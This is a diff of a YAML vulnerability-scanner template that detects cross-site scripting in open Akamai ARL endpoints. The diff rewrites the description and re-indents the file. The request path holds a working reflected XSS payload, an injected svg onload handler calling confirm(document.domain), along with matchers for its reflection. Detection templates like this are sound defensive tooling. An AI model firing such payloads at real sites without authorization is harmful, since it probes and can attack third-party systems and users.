@@ -4,13 +4,13 @@ info:
   name: Open Akamai ARL - Cross-Site Scripting
   author: pdteam
   severity: high
-  description: Open Akamai ARL contains a cross-site scripting vulnerability. An attacker can execute arbitrary script in the browser of an unsuspecting user in the context of the affected site.
+  description: An Akamai ARL service has a Cross-Site Scripting (XSS) flaw. This allows attackers to run malicious code in a user's browser, potentially stealing data or impersonating them. The IT team should investigate and apply necessary security updates.
   reference:
-    - https://github.com/war-and-code/akamai-arl-hack
-    - https://twitter.com/SpiderSec/status/1421176297548435459
-    - https://warandcode.com/post/akamai-arl-hack/
-    - https://github.com/cybercdh/goarl
-    - https://community.akamai.com/customers/s/article/WebPerformanceV1V2ARLChangeStartingFebruary282021?language=en_US
+  - https://github.com/war-and-code/akamai-arl-hack
+  - https://twitter.com/SpiderSec/status/1421176297548435459
+  - https://warandcode.com/post/akamai-arl-hack/
+  - https://github.com/cybercdh/goarl
+  - https://community.akamai.com/customers/s/article/WebPerformanceV1V2ARLChangeStartingFebruary282021?language=en_US
   classification:
     cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N
     cvss-score: 7.2
@@ -20,20 +20,20 @@ info:
   tags: akamai,xss,misconfig,vuln
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}/7/0/33/1d/www.citysearch.com/search?what=x&where=place%22%3E%3Csvg+onload=confirm(document.domain)%3E"
+- method: GET
+  path:
+  - "{{BaseURL}}/7/0/33/1d/www.citysearch.com/search?what=x&where=place%22%3E%3Csvg+onload=confirm(document.domain)%3E"
 
-    matchers-condition: and
-    matchers:
-      - type: word
-        condition: and
-        words:
-          - '"><svg onload=confirm(document.domain)>'
-          - 'Suggestions for improving the results'
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"><svg onload=confirm(document.domain)>'
+    - 'Suggestions for improving the results'
 
-      - type: word
-        part: header
-        words:
-          - 'text/html'
+  - type: word
+    part: header
+    words:
+    - 'text/html'
 # digest: 4a0a00473045022054d0bbfdb730d8916d52180d769f31d37d745673f0b892165e15de772cb4a6df022100f8c96044b2817a6b3858263803285312b85ac1a1602b110c5da399105b5e2a10:922c64590222798bb761d5b6d8e72950
